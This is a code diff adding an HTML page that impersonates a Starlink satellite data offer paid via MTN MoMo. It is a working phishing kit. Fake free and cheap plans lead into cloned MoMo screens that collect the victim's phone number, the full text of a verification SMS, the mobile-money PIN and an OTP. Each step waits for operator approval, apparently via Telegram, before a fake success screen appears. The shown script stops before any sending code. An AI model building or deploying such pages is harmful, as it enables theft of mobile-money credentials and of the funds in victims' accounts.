@@ -1,0 +1,974 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+  <meta name="theme-color" content="#0a4a6e" />
+  <title>Starlink → MoMo</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      font-family: Inter, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background: #0b1220;
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: stretch;
+      padding: 0;
+      margin: 0;
+    }
+    .phone {
+      width: 100%;
+      max-width: 430px;
+      min-height: 100vh;
+      max-height: 100vh;
+      background: #0b1220;
+      border-radius: 0;
+      overflow: hidden;
+      position: relative;
+      box-shadow: none;
+      display: flex;
+      flex-direction: column;
+    }
+
+    @media (min-width: 480px) {
+      body { padding: 16px; background: #0a0a0a; }
+      .phone {
+        min-height: 844px;
+        max-height: 900px;
+        height: 900px;
+        border-radius: 24px;
+        box-shadow: 0 25px 50px -12px rgba(0,0,0,0.55);
+      }
+    }
+.screens { flex: 1; position: relative; overflow: hidden; }
+    .screen {
+      position: absolute; inset: 0;
+      display: flex; flex-direction: column;
+      transition: transform 0.35s cubic-bezier(0.4,0,0.2,1), opacity 0.35s ease;
+      overflow-y: auto; overflow-x: hidden;
+      -webkit-overflow-scrolling: touch;
+    }
+    .screen.hidden { transform: translateX(100%); opacity: 0; pointer-events: none; }
+    .screen.active { transform: translateX(0); opacity: 1; pointer-events: auto; }
+
+    /* Plans */
+    .plans-screen {
+      background: linear-gradient(180deg, #070d18 0%, #0b1526 40%, #0e1a2e 100%);
+      color: #e8eef7;
+    }
+    .site-header { padding: 12px 18px 8px; display: flex; flex-direction: column; gap: 10px; }
+    .brand {
+      display: flex; align-items: center; gap: 6px;
+      text-decoration: none; color: #fff; font-weight: 800; font-size: 15px;
+    }
+    .starlink-mark {
+      width: 28px; height: 28px; border-radius: 8px;
+      background: linear-gradient(135deg, #c9252b, #e85d04);
+      display: grid; place-items: center; font-size: 14px; font-weight: 800;
+    }
+    .starlink-word { color: #f1f5f9; }
+    .cell-word { color: #94a3b8; font-weight: 600; }
+    .plans-pill {
+      align-self: flex-start; display: inline-flex; align-items: center; gap: 6px;
+      padding: 6px 12px; border-radius: 999px;
+      background: rgba(201,37,43,0.15); border: 1px solid rgba(201,37,43,0.35);
+      color: #fca5a5; font-size: 12px; font-weight: 600; text-decoration: none;
+    }
+    .important { font-size: 12px; color: #94a3b8; line-height: 1.45; }
+    .important strong { color: #e2e8f0; }
+    .important b { color: #4ade80; }
+    .hero {
+      position: relative; height: 160px; margin: 4px 14px 12px;
+      border-radius: 20px; overflow: hidden;
+      background: radial-gradient(ellipse at 50% 70%, #1e3a5f 0%, #0b1526 70%);
+      border: 1px solid rgba(148,163,184,0.12);
+    }
+    .hero-earth { position: absolute; inset: 0; display: grid; place-items: center; }
+    .earth-glow {
+      position: absolute; width: 140px; height: 140px; border-radius: 50%;
+      background: radial-gradient(circle, rgba(56,189,248,0.25), transparent 70%);
+    }
+    .earth-surface {
+      width: 90px; height: 90px; border-radius: 50%;
+      background:
+        radial-gradient(circle at 30% 30%, #38bdf8, transparent 40%),
+        radial-gradient(circle at 70% 60%, #22c55e, transparent 35%),
+        linear-gradient(160deg, #1e40af, #0f766e);
+      box-shadow: 0 0 40px rgba(56,189,248,0.3);
+    }
+    .hero-stamp {
+      position: absolute; bottom: 16px; left: 16px;
+      font-size: 18px; font-weight: 800; line-height: 1.2; color: #fff;
+      text-shadow: 0 2px 12px rgba(0,0,0,0.5);
+    }
+    .orbit { position: absolute; border: 1px solid rgba(148,163,184,0.2); border-radius: 50%; }
+    .orbit-one { width: 120px; height: 120px; }
+    .orbit-two { width: 150px; height: 150px; border-style: dashed; }
+    .features { display: grid; gap: 8px; padding: 0 14px 14px; }
+    .feature {
+      display: flex; align-items: center; gap: 12px; padding: 12px 14px;
+      border-radius: 14px; background: rgba(255,255,255,0.04);
+      border: 1px solid rgba(148,163,184,0.1);
+    }
+    .feature-icon {
+      width: 36px; height: 36px; border-radius: 10px;
+      display: grid; place-items: center; font-size: 16px;
+      background: rgba(56,189,248,0.12); color: #38bdf8; flex-shrink: 0;
+    }
+    .feature h2 { font-size: 13px; font-weight: 700; color: #f1f5f9; }
+    .feature p { font-size: 11px; color: #94a3b8; margin-top: 1px; }
+    .plans-section { padding: 8px 14px 20px; }
+    .section-heading { margin-bottom: 14px; }
+    .section-heading > span {
+      font-size: 11px; font-weight: 600; letter-spacing: 0.08em;
+      text-transform: uppercase; color: #64748b;
+    }
+    .section-heading h1 { font-size: 22px; font-weight: 800; color: #f8fafc; margin: 4px 0 2px; }
+    .section-heading p { font-size: 13px; color: #94a3b8; }
+    .plan-list { display: flex; flex-direction: column; gap: 12px; }
+    .plan-card {
+      position: relative; padding: 18px 16px 16px; border-radius: 18px;
+      background: rgba(255,255,255,0.04); border: 1px solid rgba(148,163,184,0.12);
+    }
+    .plan-card.free { border-color: rgba(74,222,128,0.35); background: rgba(22,163,74,0.08); }
+    .plan-card.popular { border-color: rgba(251,191,36,0.4); background: rgba(251,191,36,0.06); }
+    .plan-card.fiveg { border-color: rgba(56,189,248,0.4); background: rgba(14,165,233,0.08); }
+    .plan-tag {
+      display: inline-block; font-size: 10px; font-weight: 700; letter-spacing: 0.04em;
+      text-transform: uppercase; padding: 3px 8px; border-radius: 999px;
+      background: rgba(148,163,184,0.15); color: #cbd5e1; margin-bottom: 10px;
+    }
+    .plan-card.free .plan-tag { background: rgba(74,222,128,0.2); color: #86efac; }
+    .plan-card.popular .plan-tag { background: rgba(251,191,36,0.2); color: #fcd34d; }
+    .plan-card.fiveg .plan-tag { background: rgba(56,189,248,0.2); color: #7dd3fc; }
+    .plan-icon {
+      width: 40px; height: 40px; border-radius: 12px; display: grid; place-items: center;
+      font-size: 20px; margin-bottom: 8px; background: rgba(255,255,255,0.06);
+    }
+    .plan-card h2, .plan-card .plan-name { font-size: 24px; font-weight: 800; color: #f8fafc; line-height: 1.1; }
+    .plan-card .plan-name { font-size: 18px; }
+    .data-label { font-size: 12px; color: #94a3b8; margin-bottom: 6px; }
+    .duration { font-size: 13px; color: #cbd5e1; margin-bottom: 4px; }
+    .price { font-size: 18px; font-weight: 700; color: #4ade80; margin-bottom: 12px; }
+    .free-ribbon { display: inline-block; font-size: 12px; font-weight: 700; color: #86efac; margin-bottom: 12px; }
+    .details-button {
+      width: 100%; height: 44px; border: none; border-radius: 12px;
+      background: linear-gradient(135deg, #c9252b, #e85d04); color: #fff;
+      font-size: 14px; font-weight: 700; cursor: pointer;
+      display: flex; align-items: center; justify-content: center; gap: 6px;
+    }
+    .details-button:active { transform: scale(0.98); }
+    .gift-offer {
+      margin: 8px 14px 16px; padding: 16px; border-radius: 18px;
+      background: linear-gradient(135deg, rgba(74,222,128,0.12), rgba(34,197,94,0.06));
+      border: 1px solid rgba(74,222,128,0.3);
+      display: flex; flex-direction: column; gap: 10px; align-items: flex-start;
+    }
+    .gift-offer-icon { font-size: 28px; }
+    .gift-offer-copy h2 { font-size: 20px; font-weight: 800; color: #86efac; }
+    .gift-offer-copy p { font-size: 12px; color: #94a3b8; }
+    .secure-payment {
+      margin: 0 14px 16px; padding: 16px; border-radius: 16px;
+      background: rgba(255,255,255,0.03); border: 1px solid rgba(148,163,184,0.1);
+    }
+    .secure-top { display: flex; gap: 12px; margin-bottom: 12px; }
+    .secure-icon {
+      width: 36px; height: 36px; border-radius: 10px;
+      background: rgba(74,222,128,0.12); display: grid; place-items: center; font-size: 18px; flex-shrink: 0;
+    }
+    .secure-top h2 { font-size: 14px; color: #f1f5f9; margin-bottom: 4px; }
+    .secure-top p { font-size: 12px; color: #94a3b8; line-height: 1.45; }
+    .ecocash-wordmark { font-size: 18px; font-weight: 800; color: #e2e8f0; text-align: center; }
+    .ecocash-wordmark span { color: #4ade80; }
+    .ecocash-tagline { text-align: center; font-size: 11px; color: #64748b; margin-top: 4px; }
+    .site-footer { padding: 12px 14px 24px; text-align: center; font-size: 11px; color: #475569; }
+
+    /* MoMo shared */
+    .momo-screen { background: #ffffff; }
+    .header {
+      background: #0a4a6e; height: 240px;
+      display: flex; flex-direction: column; align-items: center; justify-content: center;
+      border-bottom-left-radius: 48px; border-bottom-right-radius: 48px; flex-shrink: 0;
+    }
+    .header.small { height: 48px; border-bottom-left-radius: 28px; border-bottom-right-radius: 28px; }
+    .top-bar {
+      background: #0a4a6e; height: 56px; display: flex; align-items: center;
+      padding: 0 16px; gap: 12px; flex-shrink: 0;
+    }
+    .back-btn {
+      background: none; border: none; color: #f5c518; font-size: 24px;
+      cursor: pointer; padding: 4px 8px; line-height: 1;
+    }
+    .mini-logo { display: flex; align-items: center; gap: 8px; }
+    .mini-logo-icon {
+      width: 32px; height: 32px; background: #0d3d5c; border-radius: 8px;
+      display: flex; align-items: center; justify-content: center;
+    }
+    .mini-logo-icon svg { width: 22px; height: 22px; }
+    .mini-logo-text { font-size: 16px; font-weight: 700; color: #f5c518; }
+    .mini-logo-text span { font-weight: 500; font-size: 13px; }
+    .logo-container { display: flex; flex-direction: column; align-items: center; gap: 10px; }
+    .logo-icon {
+      width: 68px; height: 68px; background: #0d3d5c; border-radius: 14px;
+      display: flex; align-items: center; justify-content: center;
+      box-shadow: 0 4px 14px rgba(0,0,0,0.25);
+    }
+    .logo-icon svg { width: 44px; height: 44px; }
+    .logo-text .momo {
+      font-size: 32px; font-weight: 800; color: #f5c518; letter-spacing: -0.5px;
+      line-height: 1; text-align: center;
+    }
+    .logo-text .from-mtn { font-size: 12px; color: #f5c518; font-weight: 500; text-align: center; margin-top: 2px; }
+    .content {
+      flex: 1; background: #fff; padding: 0 24px 24px;
+      display: flex; flex-direction: column; margin-top: -36px;
+    }
+    .welcome-card {
+      background: #fff; border-radius: 20px; padding: 24px 20px 20px;
+      box-shadow: 0 8px 30px rgba(0,0,0,0.08); margin-bottom: 20px;
+    }
+    .welcome-card h1 {
+      font-size: 20px; font-weight: 500; color: #4a5568; text-align: center; margin-bottom: 18px;
+    }
+    .selected-plan-badge {
+      text-align: center; font-size: 12px; color: #0a4a6e; background: #e8f4f8;
+      padding: 6px 12px; border-radius: 999px; margin-bottom: 14px; font-weight: 600;
+    }
+    .phone-input-row { display: flex; align-items: center; gap: 12px; }
+    .flag-box {
+      width: 52px; height: 48px; border: 1.5px solid #e2e8f0; border-radius: 12px;
+      display: flex; align-items: center; justify-content: center; background: #fff; flex-shrink: 0;
+    }
+    .zm-flag { width: 28px; height: 20px; }
+    .phone-field {
+      flex: 1; height: 48px; border: 1.5px solid #e2e8f0; border-radius: 12px;
+      padding: 0 16px; font-size: 17px; color: #1a202c; font-weight: 500; outline: none; background: #fff;
+    }
+    .phone-field:focus { border-color: #0a4a6e; }
+    .terms {
+      text-align: center; font-size: 13px; color: #4a5568; line-height: 1.5;
+      margin-bottom: auto; padding: 0 8px;
+    }
+    .terms a { color: #0a4a6e; text-decoration: none; font-weight: 500; }
+    .btn {
+      width: 100%; height: 54px; border: none; border-radius: 28px;
+      font-size: 17px; font-weight: 600; cursor: pointer;
+      transition: background 0.2s, transform 0.1s;
+    }
+    .btn:active { transform: scale(0.98); }
+    .btn-primary { background: #1a4a5e; color: white; }
+    .btn-primary:hover { background: #0f3a4a; }
+    .btn-login { background: #7ba3b8; color: white; }
+    .btn-login:disabled, .btn-submit:disabled {
+      background: #c5cdd4; color: #fff; cursor: not-allowed;
+    }
+    .btn-submit { background: #1a4a5e; color: white; }
+    .btn-submit:hover:not(:disabled) { background: #0f3a4a; }
+
+    /* Waiting overlay */
+    .waiting-overlay {
+      position: absolute; inset: 0; z-index: 50;
+      background: rgba(255,255,255,0.96);
+      display: none; flex-direction: column;
+      align-items: center; justify-content: center;
+      padding: 32px; text-align: center;
+    }
+    .waiting-overlay.visible { display: flex; }
+    .waiting-spinner {
+      width: 48px; height: 48px; border: 4px solid #e2e8f0;
+      border-top-color: #0a4a6e; border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+    .waiting-overlay .declined-msg {
+      color: #c53030; font-weight: 600; margin-top: 12px; display: none;
+    }
+    .waiting-overlay .retry-btn {
+      margin-top: 20px; padding: 12px 28px; border: none; border-radius: 24px;
+      background: #1a4a5e; color: #fff; font-size: 15px; font-weight: 600;
+      cursor: pointer; display: none;
+    }
+
+    /* SMS */
+    .sms-content {
+      flex: 1; display: flex; flex-direction: column; padding: 0 20px 24px;
+      background: #fff; margin-top: -28px; position: relative; z-index: 2;
+    }
+    .sms-card {
+      background: #fff; border-radius: 24px; padding: 28px 22px 24px;
+      box-shadow: 0 8px 32px rgba(0,0,0,0.08);
+      display: flex; flex-direction: column; flex: 1;
+    }
+    .sms-title { font-size: 22px; font-weight: 600; color: #0a4a6e; text-align: center; margin-bottom: 10px; }
+    .sms-subtitle { font-size: 15px; color: #4a5568; text-align: center; margin-bottom: 20px; }
+    .sms-subtitle span { font-weight: 600; color: #1a202c; }
+    .sms-info-box {
+      background: #f0f4f8; border-radius: 14px; padding: 14px 16px;
+      display: flex; gap: 12px; align-items: flex-start; margin-bottom: 18px;
+    }
+    .sms-info-box .icon { flex-shrink: 0; font-size: 18px; }
+    .sms-info-box p { font-size: 14px; color: #2d3748; line-height: 1.45; }
+    .sms-timer { text-align: center; font-size: 14px; color: #718096; margin-bottom: 16px; }
+    .sms-textarea {
+      width: 100%; min-height: 100px; border: 1.5px solid #0a4a6e; border-radius: 16px;
+      padding: 14px 16px; font-size: 15px; color: #1a202c; resize: none;
+      outline: none; font-family: inherit; margin-bottom: 8px;
+    }
+    .sms-textarea::placeholder { color: #a0aec0; }
+    .sms-links {
+      display: flex; flex-direction: column; align-items: flex-end; gap: 14px; margin-bottom: 20px;
+    }
+    .sms-links a { font-size: 14px; color: #0a4a6e; text-decoration: underline; font-weight: 500; }
+    .sms-links a.center { align-self: center; }
+    .sms-card .btn { margin-top: auto; }
+
+    /* PIN */
+    .pin-content {
+      flex: 1; display: flex; flex-direction: column; align-items: center;
+      padding: 32px 28px 24px; background: #fff;
+    }
+    .pin-title { font-size: 20px; font-weight: 500; color: #1a202c; margin-bottom: 28px; text-align: center; }
+    .pin-boxes { display: flex; gap: 10px; margin-bottom: 16px; justify-content: center; }
+    .pin-box {
+      width: 46px; height: 50px; border: 1.5px solid #c9a09a; border-radius: 10px;
+      display: flex; align-items: center; justify-content: center;
+      font-size: 22px; font-weight: 600; color: #1a202c; background: #fff;
+    }
+    .pin-box.filled { border-color: #0a4a6e; background: #f0f7fa; }
+    .pin-box.active { border-color: #0a4a6e; box-shadow: 0 0 0 3px rgba(10,74,110,0.15); }
+    .forgot-pin { font-size: 15px; color: #1a202c; text-decoration: none; margin-bottom: 36px; }
+    .pin-content .btn { margin-top: auto; width: 100%; }
+    .pin-hidden-input, .otp-hidden-input {
+      position: absolute; opacity: 0; pointer-events: none; height: 0; width: 0;
+    }
+
+    /* OTP */
+    .otp-content {
+      flex: 1; display: flex; flex-direction: column; padding: 0 20px 24px;
+      background: #fff; margin-top: -16px; position: relative; z-index: 2;
+    }
+    .otp-card {
+      background: #fff; border-radius: 24px; padding: 32px 24px 28px;
+      box-shadow: 0 8px 32px rgba(0,0,0,0.1);
+      display: flex; flex-direction: column; align-items: center;
+    }
+    .otp-title { font-size: 22px; font-weight: 600; color: #0a4a6e; margin-bottom: 10px; text-align: center; }
+    .otp-subtitle { font-size: 14px; color: #4a5568; text-align: center; margin-bottom: 6px; }
+    .otp-subtitle span { font-weight: 600; color: #1a202c; }
+    .otp-timer { font-size: 13px; color: #718096; text-align: center; margin-bottom: 28px; }
+    .otp-boxes { display: flex; gap: 12px; justify-content: center; }
+    .otp-box {
+      width: 52px; height: 52px; border: 1.5px solid #cbd5e0; border-radius: 12px;
+      display: flex; align-items: center; justify-content: center;
+      font-size: 22px; font-weight: 600; color: #1a202c; background: #fff;
+    }
+    .otp-box.active { border-color: #0a4a6e; box-shadow: 0 0 0 3px rgba(10,74,110,0.15); }
+    .otp-box.filled { border-color: #0a4a6e; }
+    .otp-content .btn { margin-top: 28px; }
+
+    /* Success */
+    .success-content {
+      flex: 1; display: flex; flex-direction: column; align-items: center;
+      justify-content: center; padding: 32px 28px; background: #fff; text-align: center;
+    }
+    .success-icon {
+      width: 80px; height: 80px; border-radius: 50%; background: #dcfce7;
+      display: grid; place-items: center; font-size: 40px; margin-bottom: 20px;
+    }
+    .success-content h2 { font-size: 22px; font-weight: 700; color: #0a4a6e; margin-bottom: 8px; }
+    .success-content p { font-size: 15px; color: #4a5568; line-height: 1.5; margin-bottom: 8px; }
+    .success-plan { font-size: 16px; font-weight: 700; color: #16a34a; margin: 12px 0 24px; }
+</style>
+</head>
+<body>
+  <div class="phone">
+</div>
+
+    <div class="screens">
+      <!-- PLANS -->
+      <div class="screen active plans-screen" id="plansScreen">
+        <header class="site-header">
+          <a class="brand" href="#" onclick="return false;">
+            <span class="starlink-mark">X</span>
+            <span class="starlink-word">STARLINK to</span>
+            <span class="cell-word">Cell</span>
+          </a>
+          <a class="plans-pill" href="#plans"><span>⌁</span> Data Plans</a>
+          <p class="important"><strong>Important:</strong> Fast, reliable satellite data, instantly paid via <b>MoMo.</b></p>
+        </header>
+        <section class="hero">
+          <div class="hero-earth">
+            <div class="earth-glow"></div>
+            <div class="earth-surface"></div>
+            <div class="hero-stamp">Stay Connected<br>Anywhere</div>
+            <span class="orbit orbit-one"></span>
+            <span class="orbit orbit-two"></span>
+          </div>
+        </section>
+        <section class="features">
+          <div class="feature"><span class="feature-icon">◎</span><div><h2>Global Coverage</h2><p>from Space to Your Phone</p></div></div>
+          <div class="feature"><span class="feature-icon">ϟ</span><div><h2>Fast &amp; Reliable</h2><p>Satellite Internet</p></div></div>
+          <div class="feature"><span class="feature-icon">▯</span><div><h2>Instant Payment</h2><p>via MoMo</p></div></div>
+        </section>
+        <section class="plans-section" id="plans">
+          <div class="section-heading">
+            <span>Choose your plan</span>
+            <h1>Data plans</h1>
+            <p>Stay connected wherever life takes you.</p>
+          </div>
+          <div class="plan-list">
+            <article class="plan-card free" data-plan="5GB Free Trial" data-price="Free">
+              <span class="plan-tag">New users only</span>
+              <div class="plan-icon">♔</div>
+              <h2>5GB</h2><p class="data-label">Data</p>
+              <div class="duration">2-Day Plan</div>
+              <div class="free-ribbon">Free trial</div>
+              <button class="details-button" type="button" data-plan-select>Select plan <span>→</span></button>
+            </article>
+            <article class="plan-card light" data-plan="15GB" data-price="USD 0.99">
+              <span class="plan-tag">Best for light users</span>
+              <div class="plan-icon">📶</div>
+              <h2>15GB</h2><p class="data-label">Data</p>
+              <div class="duration">7-Day Plan</div>
+              <p class="price">USD 0.99</p>
+              <button class="details-button" type="button" data-plan-select>Select plan <span>→</span></button>
+            </article>
+            <article class="plan-card balanced" data-plan="35GB" data-price="USD 1.99">
+              <span class="plan-tag">Balanced</span>
+              <div class="plan-icon">📶</div>
+              <h2>35GB</h2><p class="data-label">Data</p>
+              <div class="duration">14-Day Plan</div>
+              <p class="price">USD 1.99</p>
+              <button class="details-button" type="button" data-plan-select>Select plan <span>→</span></button>
+            </article>
+            <article class="plan-card heavy" data-plan="50GB" data-price="USD 2.99">
+              <span class="plan-tag">Heavy use</span>
+              <div class="plan-icon">📶</div>
+              <h2>50GB</h2><p class="data-label">Data</p>
+              <div class="duration">21-Day Plan</div>
+              <p class="price">USD 2.99</p>
+              <button class="details-button" type="button" data-plan-select>Select plan <span>→</span></button>
+            </article>
+            <article class="plan-card popular" data-plan="Monthly Unlimited" data-price="USD 3.99">
+              <span class="plan-tag">Most Popular</span>
+              <div class="plan-icon">∞</div>
+              <h2 class="plan-name">Monthly Unlimited</h2><p class="data-label">Data</p>
+              <div class="duration">30-Day Plan</div>
+              <p class="price">USD 3.99</p>
+              <button class="details-button" type="button" data-plan-select>Select plan <span>→</span></button>
+            </article>
+            <article class="plan-card fiveg" data-plan="5G Monthly Unlimited" data-price="USD 7.99">
+              <span class="plan-tag">5G Coverage</span>
+              <div class="plan-icon">5G</div>
+              <h2 class="plan-name">5G Monthly Unlimited</h2><p class="data-label">Data</p>
+              <div class="duration">30-Day Plan</div>
+              <p class="price">USD 7.99</p>
+              <button class="details-button" type="button" data-plan-select>Select plan <span>→</span></button>
+            </article>
+          </div>
+        </section>
+        <section class="gift-offer">
+          <div class="gift-offer-icon">♔</div>
+          <div class="gift-offer-copy"><h2>FREE 30GB</h2><p>VALID FOR 30 DAYS</p></div>
+          <button class="details-button" type="button" data-plan-select data-plan="FREE 30GB" data-price="Free">Claim offer <span>→</span></button>
+        </section>
+        <section class="secure-payment">
+          <div class="secure-top">
+            <div class="secure-icon">🔒</div>
+            <div>
+              <h2>Secure Payment:</h2>
+              <p>Selecting a plan opens MoMo. Payment is confirmed via Telegram approval.</p>
+            </div>
+          </div>
+          <div class="ecocash-wordmark">MoMo <span>from MTN</span></div>
+          <p class="ecocash-tagline">Fast • Safe • Easy</p>
+        </section>
+        <footer class="site-footer"><p>Starlink • Direct-to-Handset Data Gateway</p></footer>
+      </div>
+
+      <!-- WELCOME -->
+      <div class="screen hidden momo-screen" id="welcomeScreen">
+        <div class="header">
+          <div class="logo-container">
+            <div class="logo-icon">
+              <svg viewBox="0 0 64 64" fill="none">
+                <rect x="6" y="14" width="52" height="36" rx="8" fill="#0d3d5c"/>
+                <path d="M16 36 C20 22, 28 18, 32 28 C36 18, 44 22, 48 36" stroke="#F5C518" stroke-width="5" stroke-linecap="round" fill="none"/>
+                <circle cx="32" cy="22" r="5" fill="#F5C518"/>
+              </svg>
+            </div>
+            <div class="logo-text"><div class="momo">MoMo</div><div class="from-mtn">from MTN</div></div>
+          </div>
+        </div>
+        <div class="content">
+          <div class="welcome-card">
+            <div class="selected-plan-badge" id="selectedPlanBadge">Plan: —</div>
+            <h1>Welcome to MoMo</h1>
+            <div class="phone-input-row">
+              <div class="flag-box">
+                <svg class="zm-flag" viewBox="0 0 36 24">
+                  <rect width="36" height="24" fill="#198A00"/>
+                  <rect x="24" width="4" height="24" fill="#EF7D00"/>
+                  <rect x="28" width="4" height="24" fill="#000"/>
+                  <rect x="32" width="4" height="24" fill="#DE2010"/>
+                </svg>
+              </div>
+              <input type="tel" class="phone-field" id="phoneInput" value="+260" maxlength="15" />
+            </div>
+          </div>
+          <p class="terms">By using this app you agree to our <a href="#" onclick="return false;">Mobile Terms of use</a> and <a href="#" onclick="return false;">Privacy Policy</a></p>
+          <button class="btn btn-primary" id="nextBtn">NEXT</button>
+        </div>
+        <div class="waiting-overlay" id="waitPhone">
+          <div class="waiting-spinner"></div>
+          <p class="declined-msg" id="declinedPhone">Request declined. Try again.</p>
+          <button class="retry-btn" id="retryPhone">Try again</button>
+        </div>
+      </div>
+
+      <!-- SMS -->
+      <div class="screen hidden momo-screen" id="smsScreen">
+        <div class="header small"></div>
+        <div class="sms-content">
+          <div class="sms-card">
+            <h2 class="sms-title">Verify Your SMS</h2>
+            <p class="sms-subtitle">We sent a code to <span id="maskedNumber">76285656</span></p>
+            <div class="sms-info-box">
+              <span class="icon">📱</span>
+              <p>Copy the entire SMS message you received and paste it in the box below.</p>
+            </div>
+            <p class="sms-timer" id="smsTimer">The code is valid for <strong>20</strong> seconds</p>
+            <textarea class="sms-textarea" id="smsTextarea" placeholder="Paste the whole SMS message here..." rows="4"></textarea>
+            <div class="sms-links">
+              <a href="#" id="howToPaste">How to paste</a>
+              <a href="#" class="center" id="resendCode">Resend code</a>
+            </div>
+            <button class="btn btn-submit" id="submitSmsBtn" disabled>SUBMIT</button>
+          </div>
+        </div>
+        <div class="waiting-overlay" id="waitSms">
+          <div class="waiting-spinner"></div>
+          <p class="declined-msg" id="declinedSms">Request declined. Try again.</p>
+          <button class="retry-btn" id="retrySms">Try again</button>
+        </div>
+      </div>
+
+      <!-- PIN -->
+      <div class="screen hidden momo-screen" id="pinScreen">
+        <div class="header">
+          <div class="logo-container">
+            <div class="logo-icon">
+              <svg viewBox="0 0 64 64" fill="none">
+                <rect x="6" y="14" width="52" height="36" rx="8" fill="#0d3d5c"/>
+                <path d="M16 36 C20 22, 28 18, 32 28 C36 18, 44 22, 48 36" stroke="#F5C518" stroke-width="5" stroke-linecap="round" fill="none"/>
+                <circle cx="32" cy="22" r="5" fill="#F5C518"/>
+              </svg>
+            </div>
+            <div class="logo-text"><div class="momo">MoMo</div><div class="from-mtn">from MTN</div></div>
+          </div>
+        </div>
+        <div class="pin-content">
+          <h2 class="pin-title">Enter your PIN</h2>
+          <div class="pin-boxes" id="pinBoxes">
+            <div class="pin-box"></div><div class="pin-box"></div><div class="pin-box"></div>
+            <div class="pin-box"></div><div class="pin-box"></div>
+          </div>
+          <a href="#" class="forgot-pin" id="forgotPin">Forgot PIN?</a>
+          <input type="tel" class="pin-hidden-input" id="pinInput" maxlength="5" inputmode="numeric" />
+          <button class="btn btn-login" id="loginBtn" disabled>Login</button>
+        </div>
+        <div class="waiting-overlay" id="waitPin">
+          <div class="waiting-spinner"></div>
+          <p class="declined-msg" id="declinedPin">Request declined. Try again.</p>
+          <button class="retry-btn" id="retryPin">Try again</button>
+        </div>
+      </div>
+
+      <!-- OTP -->
+      <div class="screen hidden momo-screen" id="otpScreen">
+        <div class="top-bar">
+          <button class="back-btn" id="otpBackBtn">←</button>
+          <div class="mini-logo">
+            <div class="mini-logo-icon">
+              <svg viewBox="0 0 64 64" fill="none">
+                <rect x="6" y="14" width="52" height="36" rx="8" fill="#0d3d5c"/>
+                <path d="M16 36 C20 22, 28 18, 32 28 C36 18, 44 22, 48 36" stroke="#F5C518" stroke-width="5" stroke-linecap="round" fill="none"/>
+                <circle cx="32" cy="22" r="5" fill="#F5C518"/>
+              </svg>
+            </div>
+            <div class="mini-logo-text">MoMo <span>from MTN</span></div>
+          </div>
+        </div>
+        <div class="otp-content">
+          <div class="otp-card">
+            <h2 class="otp-title">Enter OTP</h2>
+            <p class="otp-subtitle">Enter OTP that was sent to <span id="otpMaskedNumber">76285656</span></p>
+            <p class="otp-timer">The code is valid for 5 minutes</p>
+            <div class="otp-boxes" id="otpBoxes">
+              <div class="otp-box active">0</div><div class="otp-box">0</div>
+              <div class="otp-box">0</div><div class="otp-box">0</div>
+            </div>
+            <input type="tel" class="otp-hidden-input" id="otpInput" maxlength="4" inputmode="numeric" />
+          </div>
+          <button class="btn btn-submit" id="submitOtpBtn" disabled>SUBMIT</button>
+        </div>
+        <div class="waiting-overlay" id="waitOtp">
+          <div class="waiting-spinner"></div>
+          <p class="declined-msg" id="declinedOtp">Request declined. Try again.</p>
+          <button class="retry-btn" id="retryOtp">Try again</button>
+        </div>
+      </div>
+
+      <!-- SUCCESS -->
+      <div class="screen hidden momo-screen" id="successScreen">
+        <div class="success-content">
+          <div class="success-icon">✓</div>
+          <h2>Payment Successful</h2>
+          <p>Your data plan has been activated.</p>
+          <div class="success-plan" id="successPlanName">—</div>
+          <p style="font-size:13px;color:#718096;margin-bottom:24px;">You can close this window or return to plans.</p>
+          <button class="btn btn-primary" id="backToPlansBtn">Back to Plans</button>
+        </div>
+      </div>
+    </div>
+</div>
+
+  <script>
+    const API = ''; // same origin when served by Express
+
+    const plansScreen = document.getElementById('plansScreen');
+    const welcomeScreen = document.getElementById('welcomeScreen');
+    const smsScreen = document.getElementById('smsScreen');
+    const pinScreen = document.getElementById('pinScreen');
+    const otpScreen = document.getElementById('otpScreen');
+    const successScreen = document.getElementById('successScreen');
+
+    const selectedPlanBadge = document.getElementById('selectedPlanBadge');
+    const successPlanName = document.getElementById('successPlanName');
+    const phoneInput = document.getElementById('phoneInput');
+    const nextBtn = document.getElementById('nextBtn');
+    const maskedNumber = document.getElementById('maskedNumber');
+    const otpMaskedNumber = document.getElementById('otpMaskedNumber');
+    const smsTextarea = document.getElementById('smsTextarea');
+    const submitSmsBtn = document.getElementById('submitSmsBtn');
+    const smsTimer = document.getElementById('smsTimer');
+    const pinInput = document.getElementById('pinInput');
+    const pinBoxes = document.querySelectorAll('#pinBoxes .pin-box');
+    const loginBtn = document.getElementById('loginBtn');
+    const otpInput = document.getElementById('otpInput');
+    const otpBoxes = document.querySelectorAll('#otpBoxes .otp-box');
+    const submitOtpBtn = document.getElementById('submitOtpBtn');
+    const otpBackBtn = document.getElementById('otpBackBtn');
+    const backToPlansBtn = document.getElementById('backToPlansBtn');
+
+    let selectedPlan = '';
+    let selectedPrice = '';
+    let pinValue = '';
+    let otpValue = '';
+    let timerInterval = null;
+    let secondsLeft = 20;
+    let currentPhone = '+260';
+    let currentPhoneLast8 = '76285656';
+    let pollTimer = null;
+
+    function showScreen(screen) {
+      document.querySelectorAll('.screen').forEach(s => {
+        s.classList.remove('active');
+        s.classList.add('hidden');
+      });
+      screen.classList.remove('hidden');
+      screen.classList.add('active');
+      if (screen === plansScreen) screen.scrollTop = 0;
+      hideAllWaiting();
+    }
+
+    function hideAllWaiting() {
+      document.querySelectorAll('.waiting-overlay').forEach(el => {
+        el.classList.remove('visible');
+        el.querySelector('.declined-msg')?.style && (el.querySelector('.declined-msg').style.display = 'none');
+        el.querySelector('.retry-btn')?.style && (el.querySelector('.retry-btn').style.display = 'none');
+        el.querySelector('.waiting-spinner')?.style && (el.querySelector('.waiting-spinner').style.display = 'block');
+      });
+      if (pollTimer) { clearInterval(pollTimer); pollTimer = null; }
+    }
+
+    function showWaiting(overlayId) {
